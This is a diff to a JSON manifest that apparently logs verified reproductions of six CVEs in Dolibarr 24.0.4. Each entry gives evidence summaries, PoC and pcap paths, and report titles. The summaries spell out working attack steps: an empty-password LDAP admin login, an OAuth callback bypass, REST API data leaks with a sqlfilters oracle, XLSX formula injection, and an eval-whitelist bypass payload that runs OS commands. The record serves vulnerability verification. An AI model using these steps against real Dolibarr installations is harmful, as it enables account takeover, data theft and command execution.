@@ -7,7 +7,17 @@
     "digest": "sha256:640e59f3c2a032a19be36648c97de82dfad8ce256e15617ff5f7e7cc9f232912",
     "role": "repro",
     "tar_sha256": "183736fc405f2c37fca4dc176854efd2dba47c57e19ca2849c344f181678f137",
-    "tar_bytes": 1241133056
+    "tar_bytes": 1241133056,
+    "slimming": {
+      "profile": "repro-rebuild",
+      "before_bytes": 1217940850,
+      "after_bytes": 1217940850,
+      "methods": [
+        "no-rebuild-legacy-image"
+      ],
+      "verified_digest": "sha256:640e59f3c2a032a19be36648c97de82dfad8ce256e15617ff5f7e7cc9f232912",
+      "no_shrink_reason": "legacy delivered image restored byte-identical; no rebuild/shrink performed to preserve verified digest"
+    }
   },
   "cves": [
     {
@@ -23,6 +33,95 @@
       "pcap": "evidence/CVE-2026-158236.pcap",
       "pcap_sha256": "992710a2332cc8deac8258ebc82f064db52dacf8360757c26a446c9a5bf983de",
       "pcap_packets": 317
+    },
+    {
+      "id": "CVE-2026-163740",
+      "verdict": "PASS",
+      "evidence": "unauthenticated POST /index.php with username=admin and empty password (authmode ldap,openid_connect) returned a logged-in session: /user/card.php?id=1 shows SuperAdmin card and admin-only /admin/index.php shows Setup page; WebDAV PROPFIND with Basic admin: (empty password) returned 207 Multi-Status and GET /dav/fileserver.php/private/apollo-admin-doc.txt returned W004-DAV-ADMIN-PRIVATE-MARKER-7d3e91a4; controls: wrong non-empty password refused on web login and DAV (401), DAV without credentials 401",
+      "verified_on": "sha256:640e59f3c2a032a19be36648c97de82dfad8ce256e15617ff5f7e7cc9f232912",
+      "verified_at": "2027-01-01T05:33:05Z",
+      "nonce": "RV-acab9441620fc1eb330609b2",
+      "poc": "poc/cve-2026-163740.py",
+      "pcap": "evidence/CVE-2026-163740.pcap",
+      "pcap_sha256": "eb9ace8b93ad105ef90189930b4f7348cba38c143df0aca94ca945d5c31e970f",
+      "pcap_packets": 163,
+      "title": "CVE-2026-163740 —— Dolibarr 24.0.4 check_user_password_ldap() 空密码 LDAP 绑定认证绕过，未认证以任意用户（含 admin）登录取会话（复现报告）",
+      "report": "REPORT-CVE-2026-163740.md"
+    },
+    {
+      "id": "CVE-2026-163722",
+      "verdict": "PASS",
+      "evidence": "authenticated API user apiuser (user.user.lire, no HRM personal-information right) with DOLAPIKEY retrieved HR personal fields of other users via GET /api/index.php/users/<id>: user 3 (owner) birth=1985-04-12 personal_email=owner.personal@example.test personal_mobile=+33612345678 iplastlogin=203.0.113.77, user 1 (admin) birth=1979-11-03 personal_email=admin.personal@example.test personal_mobile=+33698765432; sqlfilters oracle returned 1 row for national_registration_number=NRN-OWNER-77004 and iplastlogin=203.0.113.77 (0 rows for a non-matching value); controls: no key 401, key without user.user.lire 403",
+      "verified_on": "sha256:640e59f3c2a032a19be36648c97de82dfad8ce256e15617ff5f7e7cc9f232912",
+      "poc": "poc/cve-2026-163722.py",
+      "verified_at": "2027-01-01T05:38:31Z",
+      "nonce": "RV-b42bd3c0655d3002a68039c7",
+      "pcap": "evidence/CVE-2026-163722.pcap",
+      "pcap_sha256": "0b0330be9bfdf0a8ffdb16fce20fa0ac519a8ceca0fe7d87eb571e3f31ee6981",
+      "pcap_packets": 80,
+      "title": "CVE-2026-163722 —— Dolibarr 24.0.4 users REST API 泄露其他用户 HR 个人信息（birth / personal_email / personal_mobile / iplastlogin），sqlfilters 可作 national_registration_number 布尔预言机（复现报告）",
+      "report": "REPORT-CVE-2026-163722.md",
+      "discovered_from": "CVE-2026-163740"
+    },
+    {
+      "id": "CVE-2026-156849",
+      "verdict": "PASS",
+      "evidence": "authenticated API user projectuser (projet:lire + societe:client:voir, NOT a contact of private project 1 public=0) with DOLAPIKEY listed tasks via GET /api/index.php/tasks: 1 row id 1 ref APOLLO-TSK-001 label 'Apollo Secret Task' description 'Private task in the private project (owned by user owner).'; controls: no key 401, restricted key (projet:lire, no societe:client:voir) got [], GET /tasks/1 -> 403, web UI /projet/card.php?id=1 and /projet/tasks.php?id=1 -> 'Access denied.'",
+      "verified_on": "sha256:640e59f3c2a032a19be36648c97de82dfad8ce256e15617ff5f7e7cc9f232912",
+      "verified_at": "2027-01-01T05:41:13Z",
+      "nonce": "RV-1dc40d2ffc14766c93d29f7e",
+      "poc": "poc/cve-2026-156849.py",
+      "pcap": "evidence/CVE-2026-156849.pcap",
+      "pcap_sha256": "dc0e28ebfd93eacf1dd905459915f8e290e044974f2969a46f2cff34a1ef0e67",
+      "pcap_packets": 105,
+      "title": "CVE-2026-156849 —— Dolibarr 24.0.4 Tasks::index() 缺失授权：REST GET /tasks 泄露未授权私有项目的任务（复现报告）",
+      "report": "REPORT-CVE-2026-156849.md",
+      "discovered_from": "CVE-2026-163740"
+    },
+    {
+      "id": "CVE-2026-163623",
+      "verdict": "PASS",
+      "evidence": "note editor owner (no export right) planted formulas through the REST API (PUT /thirdparties/1 and PUT /contacts/1); admin then exported ExportDataset_company_2 (societe_2) as excel2007 and the XLSX sheet has live formula cells for c.note_private=<f>1+1</f>, c.note_public=<f>CONCATENATE(\"W004-CONTACT-FORMULA\",1+1)</f>, s.note_private=<f>1+1</f>, s.note_public=<f>CONCATENATE(\"W004-THIRDPARTY-FORMULA\",1+1)</f>; control: Text-typed firstname '=1+1' is escaped to string \"'=1+1\" (not a formula) and owner has no export right (Access denied)",
+      "verified_on": "sha256:640e59f3c2a032a19be36648c97de82dfad8ce256e15617ff5f7e7cc9f232912",
+      "verified_at": "2027-01-01T05:45:39Z",
+      "nonce": "RV-b0b760c5563b7ff1407a1cd2",
+      "poc": "poc/cve-2026-163623.py",
+      "pcap": "evidence/CVE-2026-163623.pcap",
+      "pcap_sha256": "7cb11ed0478afcf0b66bdbe25c52bc3b93c316b5a017f66c9507c7b0e989b7a2",
+      "pcap_packets": 360,
+      "title": "CVE-2026-163623 —— Dolibarr 24.0.4 「Contacts and their companies」(ExportDataset_company_2) XLSX 导出公式注入（CWE-1236）（复现报告）",
+      "report": "REPORT-CVE-2026-163623.md",
+      "discovered_from": "CVE-2026-163740"
+    },
+    {
+      "id": "CVE-2026-162901",
+      "verdict": "PASS",
+      "evidence": "unauthenticated callback state=forlogin-openid-<r> (scope openid only, no email) -> id_token without email claim -> User::fetch(0,'','',0,-1,null,0,1) returns the single user admin -> redirect username=admin&actionlogin=login&afteroauthloginreturn=google -> session authenticated as SuperAdmin (user/card.php?id=1 'SuperAdmin - Card', /admin/index.php 'Setup'); controls refused: state mismatch, unstored state, unknown email claim ('was not found'), state without forlogin- prefix",
+      "verified_on": "sha256:640e59f3c2a032a19be36648c97de82dfad8ce256e15617ff5f7e7cc9f232912",
+      "verified_at": "2027-01-01T05:51:32Z",
+      "nonce": "RV-499b79c679309fbd275ba164",
+      "poc": "poc/cve-2026-162901.py",
+      "pcap": "evidence/CVE-2026-162901.pcap",
+      "pcap_sha256": "6136edf316007c10a967fcbbfff4f555fe2c33cfebea4c09fc8e3c72a6508d12",
+      "pcap_packets": 196,
+      "title": "CVE-2026-162901 —— Dolibarr 24.0.4 google_oauthcallback.php 认证绕过：id_token 缺 email claim 时 User::fetch() 返回实例唯一用户（管理员）（复现报告）",
+      "report": "REPORT-CVE-2026-162901.md",
+      "discovered_from": "CVE-2026-163740"
+    },
+    {
+      "id": "CVE-2026-155827",
+      "verdict": "PASS",
+      "evidence": "admin sets computed extrafield w004rce to ['new User' => 'exec']['new User']('id'); GET /societe/card.php?id=1 evaluates it through dol_eval_standard() (whitelist regex captures only \"'new User']\" -> sees 'new User' class User -> allowed) and exec('id') runs as www-data; card shows 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'; control: direct exec('id') is rejected ('Bad string syntax to evaluate ... white-listed functions') and produces no output",
+      "verified_on": "sha256:640e59f3c2a032a19be36648c97de82dfad8ce256e15617ff5f7e7cc9f232912",
+      "verified_at": "2027-01-01T05:55:16Z",
+      "nonce": "RV-23ea22660f5bcf0ab54c40b8",
+      "poc": "poc/cve-2026-155827.py",
+      "pcap": "evidence/CVE-2026-155827.pcap",
+      "pcap_sha256": "04759918c1add55e741cde8f2a853a882c677e5bba7e98b0b9ea6cc18ae5b878",
+      "pcap_packets": 276,
+      "title": "CVE-2026-155827 —— Dolibarr 24.0.4 dol_eval_standard() 数组下标调用绕过白名单 → 已认证管理员通过 extrafield computed 字段执行任意 OS 命令（复现报告）",
+      "report": "REPORT-CVE-2026-155827.md",
+      "discovered_from": "CVE-2026-163740"
     }
   ]
 }
